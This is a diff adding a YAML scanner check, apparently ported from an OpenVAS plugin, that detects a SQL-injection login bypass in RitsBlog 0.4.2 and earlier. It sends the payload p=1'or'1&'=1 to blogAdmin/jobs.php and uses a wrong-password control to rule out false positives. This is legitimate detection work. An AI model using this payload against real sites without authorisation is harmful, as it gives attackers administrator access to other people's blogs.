@@ -1,0 +1,119 @@
+# RitsBlog <= 0.4.2 blogAdmin/jobs.php login SQL injection (no CVE)
+#
+# RitsBlog does not sanitise the password passed to blogAdmin/jobs.php?j=login, so p=1'or'1&'=1 satisfies the
+# login query and the page answers "Password found. Loging in...<script>".
+#
+# Detection (QoD 75): jobs.php must answer 200, the injected login must return the success message, and a login
+# with a random wrong password must not, so servers that answer every request alike are not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2009/gb_ritsblog_sqli_vuln.nasl (GPL-2.0-only). Improvement over the NVT:
+# wrong-password control.
+uid: e5be1206-0b64-44c7-b509-b1d6c634fc6f
+name: "RitsBlog jobs.php login SQL injection"
+description: |
+  RitsBlog 0.4.2 and earlier builds the administrator login query from the unsanitised password parameter of
+  blogAdmin/jobs.php, so a crafted password logs in without knowing it.
+
+  This check requests blogAdmin/jobs.php under /blog, /ritsblog, /RitsBlog and the web root, then sends the login
+  with the injected password p=1'or'1&'=1 and reports the blog when the reply holds the success message "Password
+  found. Loging in...". A login with a random wrong password must not return it, so catch-all servers are not
+  reported.
+cves: []
+severity: high
+category: sqli
+confidence_base: 0.30
+tags: [ritsblog, sqli, login-bypass]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ wrong: rand_hex(8) }
+    store_as: g
+
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-inj
+    action: set_var
+    var_name: inj
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: probe-dir
+    action: set_var
+    var_name: dir
+    var_value: ""
+    loop:
+      var: dir
+      over: ["/blog", "/ritsblog", "/RitsBlog", ""]
+
+  - id: page
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{dir}}/blogAdmin/jobs.php"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: page
+
+  - id: inject
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "page.status == 200"
+    path: "{{dir}}/blogAdmin/jobs.php?j=login&p=1%27or%271&%27=1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: inj
+
+  - id: gate
+    action: script
+    code: |
+      let b = if type_of(inj.body) == "string" { inj.body } else { "" };
+      #{ ok: page.status == 200 && inj.status == 200 && ereg("Password found\\. Loging in\\.\\.\\.<script>", b) }
+    store_as: m
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    condition: "m.ok"
+    path: "{{dir}}/blogAdmin/jobs.php?j=login&p={{g.wrong}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    code: |
+      let b = if type_of(ctl.body) == "string" { ctl.body } else { "" };
+      #{ ok: m.ok && ctl.status > 0 && !ereg("Password found", b) }
+    store_as: v
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "RitsBlog jobs.php login SQL injection"
+        description: "The injected password p=1'or'1&'=1 on blogAdmin/jobs.php?j=login returned the login success message, while a random wrong password did not."
+        remediation: "Upgrade RitsBlog or replace it, and restrict access to blogAdmin/ to trusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}/blogAdmin/jobs.php?j=login&p=1'or'1&'=1 returned 'Password found. Loging in...'"
+      stop: true
